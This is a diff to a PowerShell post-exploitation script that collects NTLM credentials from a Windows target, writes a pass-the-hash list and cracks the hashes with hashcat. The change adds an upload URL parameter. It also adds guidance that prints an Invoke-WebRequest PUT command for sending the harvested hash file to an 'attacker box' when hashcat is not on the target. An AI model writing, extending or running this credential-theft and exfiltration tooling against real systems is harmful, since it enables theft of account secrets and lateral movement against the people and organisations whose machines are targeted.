@@ -27,7 +27,8 @@ param(
     [switch]$SkipChecks,
     [string]$Json,
     [string]$HashFile,
-    [string]$Wordlist
+    [string]$Wordlist,
+    [string]$UploadUrl
 )
 
 $ErrorActionPreference = "SilentlyContinue"
@@ -274,25 +275,40 @@ if ($ntlmCreds.Count -gt 0) {
     Write-Host (DIM "  wrote pass-the-hash list -> $pthFile")
 
     # ------------------------------------------------------- hashcat auto-crack -
-    if ($Wordlist) {
+    # hashcat is almost never installed on a Windows target -- check regardless
+    # of -Wordlist so we can point you at transferring the file off-target
+    # instead of leaving that as a manual step to work out afterward.
+    $hashcatExe = (Get-Command hashcat.exe -ErrorAction SilentlyContinue).Source
+    $crackedLocally = $false
+    if ($Wordlist -and $hashcatExe) {
         if (-not (Test-Path $Wordlist)) {
             Write-Host (YEL "  [i] -Wordlist path not found ($Wordlist) -- skipping auto-crack.")
         } else {
-            $hashcatExe = (Get-Command hashcat.exe -ErrorAction SilentlyContinue).Source
-            if (-not $hashcatExe) {
-                Write-Host (YEL "  [i] -Wordlist given but hashcat.exe not on PATH -- skipping auto-crack.")
-            } else {
-                Write-Host (DIM "  running hashcat -m 1000 against $pthFile ...")
-                $potfile = [IO.Path]::ChangeExtension($HashFile, ".pot")
-                & $hashcatExe -m 1000 $pthFile $Wordlist --potfile-path $potfile --quiet 2>$null | Out-Null
-                if (Test-Path $potfile) {
-                    Get-Content $potfile | ForEach-Object {
-                        $parts = $_ -split ':', 2
-                        if ($parts.Count -eq 2) { $cracked[$parts[0].ToLower()] = $parts[1] }
-                    }
+            Write-Host (DIM "  running hashcat -m 1000 against $pthFile ...")
+            $potfile = [IO.Path]::ChangeExtension($HashFile, ".pot")
+            & $hashcatExe -m 1000 $pthFile $Wordlist --potfile-path $potfile --quiet 2>$null | Out-Null
+            if (Test-Path $potfile) {
+                Get-Content $potfile | ForEach-Object {
+                    $parts = $_ -split ':', 2
+                    if ($parts.Count -eq 2) { $cracked[$parts[0].ToLower()] = $parts[1] }
                 }
-                Write-Host (DIM "  hashcat done -- $($cracked.Count)/$($ntlmCreds.Count) hash(es) cracked.")
             }
+            Write-Host (DIM "  hashcat done -- $($cracked.Count)/$($ntlmCreds.Count) hash(es) cracked.")
+            $crackedLocally = $true
+        }
+    }
+
+    if (-not $crackedLocally) {
+        Write-Host ""
+        if (-not $hashcatExe) {
+            Write-Host (YEL "  [i] hashcat.exe isn't on this machine (expected -- targets rarely have it). Crack on your attacker box instead:")
+        } else {
+            Write-Host (YEL "  [i] No -Wordlist given -- pass one to crack here, or crack on your attacker box:")
+        }
+        if ($UploadUrl) {
+            Write-Host "    $(DIM "-> iwr -Method Put -InFile $HashFile -Uri $UploadUrl/$HashFile")"
+        } else {
+            Write-Host "    $(DIM "-> copy $HashFile off-target (e.g. markserve upload), then: hashcat -m 1000 $HashFile <wordlist>")"
         }
     }
 }
